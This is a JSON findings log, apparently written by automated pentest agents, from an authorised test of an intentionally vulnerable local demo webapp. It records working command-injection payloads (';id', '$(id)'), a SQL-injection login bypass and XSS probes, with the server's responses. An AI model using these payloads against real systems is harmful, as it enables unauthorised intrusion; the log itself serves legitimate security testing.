@@ -1,0 +1,416 @@
+[
+	{
+		"id": "fct_572f07c8",
+		"summary": "OS command injection in /ping?host is reproducible against the live target",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "GET /ping?host=127.0.0.1%3B+id -\u003e \"127.0.0.1\\nuid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)\"; GET /ping?host=%24%28id%29 -\u003e \"uid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)\" (go test -v ./poc/ PASS)",
+		"asset_ids": [
+			"ast_a005e1e9"
+		],
+		"finding_ids": [
+			"fnd_7e157605"
+		],
+		"source": "Lenka Proofelli",
+		"created_at": "2026-12-14 12:23:38",
+		"updated_at": "2026-12-14 12:23:38",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_408da3d2",
+		"summary": "No reflected XSS in /search?q or /ping?host (negative)",
+		"detail": "/search?q=\u003cscript\u003ealert(1)\u003c/script\u003e returned an empty \u003cul\u003e (input not reflected; results are html.escape'd). /ping?host=\u003cscript\u003ealert(1)\u003c/script\u003e returned `/bin/sh: 1: Syntax error: \"(\" unexpected`, i.e. the payload was passed to a shell, not reflected into HTML.",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "GET /search?q=%3Cscript%3Ealert%281%29%3C%2Fscript%3E -\u003e 200, body ends `\u003ch1\u003eSearch\u003c/h1\u003e\u003cul\u003e\u003c/ul\u003e`; GET /ping?host=%3Cscript%3E...%3E -\u003e 200, body `/bin/sh: 1: Syntax error: \"(\" unexpected`",
+		"tags": [
+			"xss",
+			"reflected",
+			"negative"
+		],
+		"source": "Ansel Proofais",
+		"created_at": "2026-12-14 12:15:06",
+		"updated_at": "2026-12-14 12:15:06",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_559bf4b2",
+		"summary": "/login also uses raw SQL string interpolation (SQLi surface) per source",
+		"detail": "Source read via the path-traversal reproduction shows handle_login builds `SELECT id, username, role FROM users WHERE username = '{username}' AND password = '{password}'` by f-string interpolation, mirroring the /search SQLi. Not separately executed here because the candidate under review was the admin/admin default credential.",
+		"kind": "observation",
+		"confidence": "inferred",
+		"evidence": "/app/server.py handle_login: query = \"SELECT id, username, role FROM users WHERE username = '{username}' AND password = '{password}'\"",
+		"finding_ids": [
+			"fnd_d96a1a2f"
+		],
+		"tags": [
+			"sqli",
+			"source-observation"
+		],
+		"source": "Ansel Proofais",
+		"created_at": "2026-12-14 12:15:06",
+		"updated_at": "2026-12-14 12:15:06",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_92aea94c",
+		"summary": "Stored XSS in /comment body left unverified (no POST performed)",
+		"detail": "Source (read via the path-traversal reproduction) shows comments are rendered with author html-escaped but body rendered raw: `\u003cstrong\u003e{html.escape(author)}\u003c/strong\u003e: {body}`. No POST was made to /comment to avoid mutating shared demo state, per the non-destructive rule.",
+		"kind": "hypothesis",
+		"confidence": "unverified",
+		"evidence": "handle_index in /app/server.py renders comment body without html.escape; handle_comment inserts author/body via parameterized INSERT.",
+		"tags": [
+			"xss",
+			"stored",
+			"unverified"
+		],
+		"source": "Ansel Proofais",
+		"created_at": "2026-12-14 12:15:06",
+		"updated_at": "2026-12-14 12:15:06",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_9e71bff3",
+		"summary": "No container images available; reproduction ran via sandbox-host go toolchain",
+		"detail": "containers.Images returned 0 available images, so the Go tests were executed with the bundled `go` program directly on the sandbox host against http://127.0.0.1:18080. Tests are still self-contained (net/http only) and runnable elsewhere.",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "containers.Images -\u003e 0 images available; go test -v ./poc/ -\u003e PASS (exit 0)",
+		"tags": [
+			"tooling",
+			"constraint"
+		],
+		"source": "Ansel Proofais",
+		"created_at": "2026-12-14 12:15:06",
+		"updated_at": "2026-12-14 12:15:06",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_b9c99052",
+		"summary": "OS command injection in /ping?host executes shell commands as nobody (real effect proven)",
+		"detail": "The /ping handler runs `subprocess.check_output(\"echo \" + host, shell=True)`. Benign payload host=127.0.0.1 returns a verbatim echo, while host=127.0.0.1; id and host=$(id) both return `uid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)`, proving shell metacharacters are interpreted and arbitrary commands execute. No candidate finding existed for this surface, so it is recorded as an observed fact for the lead to triage.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "GET /ping?host=127.0.0.1%3B+id -\u003e 200 body: \"127.0.0.1\\nuid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)\\n\"; GET /ping?host=%24%28id%29 -\u003e 200 body: \"uid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)\\n\"",
+		"tags": [
+			"command-injection",
+			"rce",
+			"shell",
+			"confirmed"
+		],
+		"source": "Ansel Proofais",
+		"created_at": "2026-12-14 12:15:06",
+		"updated_at": "2026-12-14 12:15:06",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_03565243",
+		"summary": "No admin/API/config files exposed (directory discovery negative)",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "/admin, /api, /.git/config, /.env, /robots.txt, /sitemap.xml all return 404 \"not found\". ffuf 83-word list only matched /, /search, /download, /ping, /healthz.",
+		"source": "Noor Scanvik",
+		"created_at": "2026-12-14 12:08:21",
+		"updated_at": "2026-12-14 12:08:21",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_0c87cce0",
+		"summary": "/healthz endpoint returns \"ok\" (200)",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -i -s http://127.0.0.1:18080/healthz -\u003e HTTP/1.0 200 OK, body \"ok\"",
+		"source": "Noor Scanvik",
+		"created_at": "2026-12-14 12:08:21",
+		"updated_at": "2026-12-14 12:08:21",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_2b86455a",
+		"summary": "/ping endpoint echoes the host parameter verbatim (text/plain); no command execution observed",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "/ping?host=127.0.0.1 -\u003e \"127.0.0.1\"; /ping?host=localhost -\u003e \"localhost\" (input echoed, Content-Type text/plain).",
+		"source": "Noor Scanvik",
+		"created_at": "2026-12-14 12:08:21",
+		"updated_at": "2026-12-14 12:08:21",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_34ba5452",
+		"summary": "/search q value is not reflected in the response body (no reflected XSS observed there)",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "/search?q=%3Cxss%3E returns empty \u003cul\u003e\u003c/ul\u003e with no \u003cxss\u003e in output; q is used only as a LIKE filter.",
+		"source": "Noor Scanvik",
+		"created_at": "2026-12-14 12:08:21",
+		"updated_at": "2026-12-14 12:08:21",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_4f92f9b0",
+		"summary": "nuclei generic vulnerability templates produced no matches against the origin",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "nuclei -u http://127.0.0.1:18080 -t http/vulnerabilities/generic/ -\u003e empty nuclei-generic.jsonl (0 bytes).",
+		"source": "Noor Scanvik",
+		"created_at": "2026-12-14 12:08:21",
+		"updated_at": "2026-12-14 12:08:21",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_b9f9c9cb",
+		"summary": "/comment author/body are rendered into home page HTML; stored XSS hypothesis not validated",
+		"kind": "hypothesis",
+		"confidence": "unverified",
+		"evidence": "Home page renders \u003cli\u003e\u003cstrong\u003edemo\u003c/strong\u003e: Hello from the demo webapp.\u003c/li\u003e. Not tested by POSTing a payload to avoid modifying app state (no persistence rule).",
+		"source": "Noor Scanvik",
+		"created_at": "2026-12-14 12:08:21",
+		"updated_at": "2026-12-14 12:08:21",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_c8dc6ccc",
+		"summary": "Search notes reveal a hidden-flag hint note \"#2 TODO: Find the hidden flag\"",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "GET /search (no q) -\u003e \u003cli\u003e#2 \u003cstrong\u003eTODO\u003c/strong\u003e: Find the hidden flag.\u003c/li\u003e",
+		"source": "Noor Scanvik",
+		"created_at": "2026-12-14 12:08:21",
+		"updated_at": "2026-12-14 12:08:21",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_da424d45",
+		"summary": "vulnx has no specific entries for exocomp-demo-webapp (custom app)",
+		"kind": "tooling",
+		"confidence": "observed",
+		"evidence": "vulnx search python returns generic Python ecosystem CVEs (1343 results) but none matching this custom demo app; full cloud search requires API key.",
+		"source": "Noor Scanvik",
+		"created_at": "2026-12-14 12:08:21",
+		"updated_at": "2026-12-14 12:08:21",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_df64c7ca",
+		"summary": "OPTIONS and HEAD methods return 501 Unsupported method",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "OPTIONS / -\u003e 501 \"Unsupported method ('OPTIONS')\"; HEAD / -\u003e 501 \"Unsupported method ('HEAD')\".",
+		"source": "Noor Scanvik",
+		"created_at": "2026-12-14 12:08:21",
+		"updated_at": "2026-12-14 12:08:21",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_06a11f39",
+		"summary": "nmap cannot open raw sockets in this sandbox (Operation not permitted)",
+		"kind": "tooling",
+		"confidence": "observed",
+		"evidence": "nmap -sV -Pn -p 18080 127.0.0.1 -\u003e \"Couldn't open a raw socket. Error: (1) Operation not permitted ... QUITTING!\" Service fingerprinting done via curl/httpx/fingerprintx instead.",
+		"tags": [
+			"tooling",
+			"nmap",
+			"sandbox"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_162d6712",
+		"summary": "vulnx unauthenticated search is rate-limited; nuclei is not available in the bundled program set",
+		"kind": "tooling",
+		"confidence": "observed",
+		"evidence": "vulnx search runs without an API key (rate-limited, \"Configure API key with 'vulnx auth' to avoid rate limits\"). programs.List does not include nuclei; no nuclei scan performed.",
+		"tags": [
+			"tooling",
+			"vulnx",
+			"nuclei"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_2506c230",
+		"summary": "No security-relevant response headers present (X-Frame-Options, X-Content-Type-Options, CSP, HSTS, X-XSS-Protection absent)",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "Root response headers were only: Server, Date, Content-Type, Content-Length. No X-*, Content-Security-Policy, or Strict-Transport-Security headers.",
+		"asset_ids": [
+			"ast_edcd9309"
+		],
+		"tags": [
+			"security-headers",
+			"http"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_36cd5850",
+		"summary": "No cookies observed (no Set-Cookie on anonymous GET requests)",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "No Set-Cookie header in responses for /, /search, /download, /ping, /login (GET), /comment (GET), /robots.txt.",
+		"asset_ids": [
+			"ast_edcd9309"
+		],
+		"tags": [
+			"cookies",
+			"http"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_57657399",
+		"summary": "Only GET and POST are routed; OPTIONS/HEAD/TRACE/PUT/DELETE/PATCH return 501 Unsupported method",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "OPTIONS -\u003e 501 'Unsupported method (OPTIONS)'; TRACE -\u003e 501; HEAD -\u003e 501; PUT -\u003e 501; DELETE -\u003e 501; PATCH -\u003e 501. POST / -\u003e 404 'not found' (routed, no handler).",
+		"asset_ids": [
+			"ast_edcd9309"
+		],
+		"tags": [
+			"http-methods"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_61efbe04",
+		"summary": "Scope limited to 127.0.0.1:18080; no other host/port was contacted",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "All requests targeted http://127.0.0.1:18080 only. No port scans of other ports were run.",
+		"tags": [
+			"scope"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_66d893b8",
+		"summary": "Application title is \"Vulnerable Webapp\" / \"Damn Vulnerable Webapp\" (intentionally insecure demo)",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "\u003ctitle\u003eVulnerable Webapp\u003c/title\u003e; \u003ch1\u003eDamn Vulnerable Webapp\u003c/h1\u003e; \"This is an intentionally insecure demo target. Find and exploit the bugs.\"",
+		"asset_ids": [
+			"ast_edcd9309"
+		],
+		"tags": [
+			"title",
+			"demo"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_740d22e4",
+		"summary": "Service banner identifies exocomp-demo-webapp/1.0 on Python/3.12.13 with HTTP/1.0 responses",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -D - http://127.0.0.1:18080/ -\u003e HTTP/1.0 200 OK; Server: exocomp-demo-webapp/1.0 Python/3.12.13; Date: ...; Content-Type: text/html; charset=utf-8; Content-Length: 1188",
+		"asset_ids": [
+			"ast_edcd9309"
+		],
+		"tags": [
+			"banner",
+			"fingerprint",
+			"python"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_7ec8cacf",
+		"summary": "No TLS on 127.0.0.1:18080 (plaintext HTTP only)",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "tlsx -u 127.0.0.1:18080 -\u003e \"Connections made using crypto/tls: 0, zcrypto/tls: 0, openssl: 0\". curl https://127.0.0.1:18080/ fails (no TLS handshake).",
+		"asset_ids": [
+			"ast_616e9ae3"
+		],
+		"tags": [
+			"tls",
+			"http"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_c77a0bac",
+		"summary": "Discovered endpoints expose likely attack surface: /search (q), /download (file), /ping (host), /comment (POST), /login (POST)",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "Homepage links/forms reveal /search?q=, /download?file=welcome.txt, /ping?host=127.0.0.1, POST /comment (author,body), POST /login (username,password). No exploitation performed (discovery only).",
+		"asset_ids": [
+			"ast_edcd9309"
+		],
+		"tags": [
+			"endpoints",
+			"attack-surface"
+		],
+		"source": "Amelie Threnberg",
+		"created_at": "2026-12-14 12:06:17",
+		"updated_at": "2026-12-14 12:06:17",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_02863b8c",
+		"summary": "Only http://127.0.0.1:18080 is in scope for this engagement",
+		"kind": "scope",
+		"confidence": "observed",
+		"evidence": "Human request: \"pentest of this probably vulnerable container that is reachable via http://127.0.0.1:18080\". Asset ast_edcd9309 marked in scope.",
+		"source": "Peanut Hamper",
+		"created_at": "2026-12-14 12:01:29",
+		"updated_at": "2026-12-14 12:01:29",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_f94ea684",
+		"summary": "Rules of engagement: proof-of-concept only, no destructive actions, no DoS, no persistence",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "Engagement defaults accepted by human; human replied \"Find all the vulnerabilities!\".",
+		"source": "Peanut Hamper",
+		"created_at": "2026-12-14 12:01:29",
+		"updated_at": "2026-12-14 12:01:29",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_b745877d",
+		"summary": "SQL injection / authentication bypass in POST /login is reproducible against the live target",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "POST /login username=admin' OR '1'='1'-- \u0026 password=anything -\u003e \"Welcome, admin (admin).\"; username=admin'-- \u0026 password=anything -\u003e \"Welcome, admin (admin).\"; baseline foo/bar -\u003e \"Invalid credentials.\" (go test -v ./poc/ PASS)",
+		"asset_ids": [
+			"ast_e358b1b6"
+		],
+		"finding_ids": [
+			"fnd_01a31a77"
+		],
+		"source": "Lenka Proofelli",
+		"created_at": "2026-12-14 12:23:38",
+		"updated_at": "2026-12-14 12:23:38",
+		"confirmed_at": "0001-01-01 00:00:00"
+	}
+]
